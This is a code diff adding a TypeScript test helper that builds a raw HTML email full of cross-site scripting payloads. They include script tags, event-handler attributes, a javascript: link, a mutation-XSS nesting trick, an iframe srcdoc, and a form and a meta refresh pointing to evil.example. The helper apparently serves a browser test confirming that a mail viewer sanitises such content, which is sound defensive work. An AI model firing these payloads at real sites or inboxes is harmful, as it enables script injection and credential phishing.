@@ -65,3 +65,31 @@ export async function deliver(base: string, to: string, raw: string): Promise<st
   }
   throw new Error("no local email endpoint");
 }
+
+/** Hostile HTML for the real-browser XSS check (REVIEW.md §A1); no dialog may ever open. */
+export function xssMail(to: string): string {
+  const html = [
+    "<p>XSS-E2E</p>",
+    "<script>alert('script')</script>",
+    "<img src=x onerror=\"alert('img')\">",
+    "<svg onload=\"alert('svg')\"><circle r=1 /></svg>",
+    "<a id=js href=\"javascript:alert('href')\">click</a>",
+    "<details open ontoggle=\"alert('toggle')\"><summary>s</summary></details>",
+    "<math><mtext><table><mglyph><style><img src=x onerror=\"alert('mxss')\"></style></mglyph></table></mtext></math>",
+    "<iframe srcdoc=\"<script>alert('iframe')</script>\"></iframe>",
+    "<form action=\"https://evil.example\"><input name=pw></form>",
+    "<meta http-equiv=refresh content=\"0;url=https://evil.example\">",
+  ].join("");
+  return [
+    "From: Tester <qa@example.com>",
+    `To: ${to}`,
+    "Subject: xss corpus",
+    `Message-ID: <x-${Math.random().toString(36).slice(2)}@example.com>`,
+    "Date: " + new Date().toUTCString(),
+    "MIME-Version: 1.0",
+    "Content-Type: text/html; charset=utf-8",
+    "",
+    html,
+    "",
+  ].join("\r\n");
+}
